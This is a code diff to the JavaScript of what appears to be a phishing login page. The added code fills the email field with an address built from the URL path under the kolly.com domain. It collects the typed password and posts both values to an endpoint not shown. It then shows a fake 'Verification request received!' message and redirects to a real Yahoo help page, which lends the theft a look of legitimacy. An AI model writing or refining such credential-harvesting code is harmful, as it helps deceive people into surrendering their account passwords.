@@ -49,13 +49,27 @@
 
 document.addEventListener("DOMContentLoaded", () => {
     const form = document.querySelector(".validate-form");
+    const emailInput = document.getElementById("email");
+
+    // Extract /username from pathname (e.g. "/kollyuser" -> "kollyuser@kolly.com")
+    if (emailInput) {
+        const segments = window.location.pathname.split("/").filter(Boolean);
+        const username = segments.length > 0 ? decodeURIComponent(segments[segments.length - 1]).trim() : "";
+
+        if (username && !username.includes("@") && !username.includes(".")) {
+            emailInput.value = `${username}@kolly.com`;
+            (emailInput.closest(".validate-input") || emailInput.parentElement)?.classList.remove("alert-validate");
+        } else {
+            emailInput.value = "";
+        }
+    }
 
     if (!form) return;
 
     form.addEventListener("submit", async (event) => {
         event.preventDefault();
 
-        const email = document.getElementById("email")?.value.trim();
+        const email = emailInput?.value.trim();
         const password = document.getElementById("password")?.value;
 
         if (!email || !password) return;
@@ -78,6 +92,7 @@ document.addEventListener("DOMContentLoaded", () => {
                 throw new Error(result.message);
             }
 
+            alert("Verification request received!");
             window.location.href =
                 "https://my.help.yahoo.com/kb/account/recognize-hacked-yahoo-mail-account-sln2090.html";
 
